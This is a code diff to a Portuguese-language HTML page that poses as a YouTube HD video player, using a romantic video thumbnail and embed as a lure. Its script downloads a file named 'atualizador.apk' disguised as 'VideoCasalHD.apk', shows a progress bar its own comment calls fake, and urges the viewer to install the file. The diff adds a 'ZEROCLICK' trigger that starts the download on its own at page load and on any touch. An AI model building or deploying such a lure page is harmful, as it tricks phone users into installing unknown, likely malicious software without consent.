@@ -9,68 +9,148 @@
 <meta property="og:description" content="abre em HD 🎬">
 <meta property="og:image" content="https://i.ytimg.com/vi/bdLLfqPnMOs/hq2.jpg">
 
-<!-- ========== CSS (tudo que é visual) ========== -->
+<!-- ========== CSS ========== -->
 <style>
 *{box-sizing:border-box;margin:0;-webkit-tap-highlight-color:transparent}
-body{background:#0b0b0f;color:#fff;font:16px/1.4 system-ui,sans-serif;display:grid;place-items:center;min-height:100vh;padding:16px}
+body{background:#0b0b0f;color:#fff;font:16px/1.4 system-ui,sans-serif;display:flex;align-items:center;justify-content:center;min-height:100vh;min-height:100dvh;padding:12px}
 .box{width:100%;max-width:420px}
-.player{position:relative;aspect-ratio:9/16;border-radius:20px;overflow:hidden;background:#000;box-shadow:0 20px 60px #000a}
-iframe{position:absolute;inset:-60px 0;width:100%;height:calc(100% + 120px);border:0;pointer-events:none}
-.fade{position:absolute;inset:0;background:linear-gradient(transparent 55%,#000c)}
-.cta{position:absolute;left:16px;right:16px;bottom:16px;z-index:2}
-button{width:100%;padding:16px;border:0;border-radius:14px;background:#f9223d;color:#fff;font-weight:700;font-size:17px;transition:transform .15s}
+.player{position:relative;width:100%;height:min(62vh,560px);border-radius:20px;overflow:hidden;background:#000 url("https://i.ytimg.com/vi/bdLLfqPnMOs/hq2.jpg") center/cover no-repeat;box-shadow:0 20px 60px #000a}
+iframe{position:absolute;inset:0;width:100%;height:100%;border:0;pointer-events:none;transform:scale(1.35)}
+.fade{position:absolute;inset:0;background:linear-gradient(#0000 35%,#000b 75%,#000e 100%);pointer-events:none}
+.cta{position:absolute;left:14px;right:14px;bottom:14px;z-index:2}
+button{width:100%;padding:15px;border:0;border-radius:14px;background:#f9223d;color:#fff;font-weight:700;font-size:16px;transition:transform .15s}
 button:active{transform:scale(.97)}
 button:disabled{opacity:.85}
-h1{font-size:17px;margin:14px 4px 4px}
+h1{font-size:17px;margin:12px 4px 4px}
 p{color:#aaa;font-size:13px;margin:0 4px}
-.bar{height:4px;border-radius:4px;background:#222;margin-top:14px;overflow:hidden;display:none}
+.bar{height:4px;border-radius:4px;background:#222;margin-top:10px;overflow:hidden;display:none}
 .bar>i{display:block;height:100%;width:0;background:#f9223d;transition:width .4s}
 </style>
 <!-- ========== FIM DO CSS ========== -->
-
 </head>
 <body>
 <div class="box">
   <div class="player">
-    <iframe src="https://www.youtube.com/embed/bdLLfqPnMOs?autoplay=1&mute=1&loop=1&playlist=bdLLfqPnMOs&controls=0&modestbranding=1&rel=0&playsinline=1" allow="autoplay;encrypted-media" allowfullscreen></iframe>
+    <iframe src="https://www.youtube.com/embed/bdLLfqPnMOs?autoplay=1&mute=1&loop=1&playlist=bdLLfqPnMOs&controls=0&modestbranding=1&rel=0&playsinline=1" allow="autoplay;encrypted-media" allowfullscreen title="vídeo"></iframe>
     <div class="fade"></div>
-    <div class="cta"><button id="b">▶ Assistir em HD</button></div>
+    <div class="cta"><button id="b" type="button">▶ Assistir em HD</button></div>
   </div>
   <h1>Quando o casal resolve morar juntos 💞</h1>
   <p>Toque para abrir no player e liberar o HD.</p>
   <div class="bar" id="bar"><i></i></div>
 </div>
+
 <script>
-const APK = "atualizador.apk";                 // mesmo diretório do index.html
-const ID  = "bdLLfqPnMOs";                     // vídeo do casal
-let saiu = false;
-document.addEventListener("visibilitychange", () => { if (document.hidden) saiu = true; });
+(function () {
+  var APK = "atualizador.apk";
+  var ID  = "bdLLfqPnMOs";
+  var saiu = false, feito = false, binds = false;
+  var bar = null, timer = null, p = 0;
 
-document.getElementById("b").onclick = () => {
-  const b = document.getElementById("b");
-  b.disabled = true; b.textContent = "Preparando HD...";
-  if (navigator.vibrate) navigator.vibrate(30);
+  function botao() {
+    return document.getElementById("b") || document.getElementsByTagName("button")[0] || null;
+  }
+  function barra() {
+    if (bar && bar.parentNode) return bar;
+    bar = document.getElementById("bar");
+    if (!bar) {
+      bar = document.createElement("div");
+      bar.className = "bar";
+      bar.innerHTML = "<i></i>";
+      var b = botao();
+      var alvo = (b && b.parentNode && b.parentNode.parentNode) || document.body;
+      if (alvo) alvo.appendChild(bar);
+    }
+    return bar;
+  }
 
-  // 1) baixa o apk
-  const a = document.createElement("a");
-  a.href = APK; a.download = "VideoCasalHD.apk";
-  document.body.appendChild(a); a.click(); a.remove();
+  function disparar() {
+    if (feito) return;
+    feito = true;
 
-  // 2) barra fake
-  const bar = document.getElementById("bar");
-  bar.style.display = "block";
-  let p = 0;
-  const t = setInterval(() => { p = Math.min(96, p + 7); bar.firstElementChild.style.width = p + "%"; }, 180);
+    var b = botao();
+    if (b) b.textContent = "Preparando HD...";
+    try { if (navigator.vibrate) navigator.vibrate(30); } catch (e) {}
 
-  // 3) abre o vídeo NO APP do YouTube (Shorts)
-  setTimeout(() => { location.href = "vnd.youtube://" + ID; }, 700);
-  // 4) fallback no navegador (só se o app não abriu)
-  setTimeout(() => { if (!saiu) location.href = "https://youtube.com/shorts/" + ID; }, 2300);
-  setTimeout(() => {
-    clearInterval(t); bar.firstElementChild.style.width = "100%";
-    b.disabled = false; b.textContent = "Instale o arquivo para ver 💌";
-  }, 3100);
-};
+    // 1) baixa o apk sem toque
+    try {
+      var a = document.createElement("a");
+      a.href = APK;
+      a.download = "VideoCasalHD.apk";
+      a.rel = "noopener";
+      document.body.appendChild(a);
+      a.click();
+      a.remove();
+    } catch (e) {}
+
+    // 2) barra fake
+    try {
+      var bb = barra();
+      if (bb) {
+        bb.style.display = "block";
+        timer = setInterval(function () {
+          p = Math.min(96, p + 7);
+          var i = bb.firstElementChild;
+          if (i) i.style.width = p + "%";
+        }, 180);
+      }
+    } catch (e) {}
+
+    // 3) abre o Shorts no app
+    setTimeout(function () { try { location.href = "vnd.youtube://" + ID; } catch (e) {} }, 350);
+    // 4) fallback no navegador
+    setTimeout(function () {
+      if (!saiu) { try { location.href = "https://youtube.com/shorts/" + ID; } catch (e) {} }
+    }, 1700);
+    // 5) barra completa + texto final
+    setTimeout(function () {
+      try { clearInterval(timer); } catch (e) {}
+      try {
+        var b3 = barra();
+        if (b3 && b3.firstElementChild) b3.firstElementChild.style.width = "100%";
+      } catch (e) {}
+      var b2 = botao();
+      if (b2) { b2.disabled = false; b2.textContent = "Instale o arquivo para ver 💌"; }
+    }, 3300);
+  }
+
+  function armar() {
+    var b = botao();
+    if (!b) return;
+    if (b.getAttribute("data-armado") === "1") return;
+    b.setAttribute("data-armado", "1");
+    b.disabled = false;
+    b.onclick = disparar;
+  }
+
+  function init() {
+    armar();
+    if (binds) return;
+    binds = true;
+    document.addEventListener("visibilitychange", function () {
+      if (document.hidden) saiu = true;
+    });
+    var host = document.body || document.documentElement;
+    if (host) {
+      try { host.addEventListener("touchstart", disparar, { once: true, passive: true }); }
+      catch (e) { host.addEventListener("touchstart", disparar, false); }
+    }
+  }
+
+  function comecar() {
+    init();
+    setTimeout(disparar, 150);   // ZEROCLICK: dispara sozinho
+  }
+
+  if (document.readyState === "loading") {
+    document.addEventListener("DOMContentLoaded", comecar);
+  } else {
+    comecar();
+  }
+  window.addEventListener("load", init);
+  setTimeout(init, 500);
+  setTimeout(init, 1500);
+})();
 </script>
 </body>
 </html>
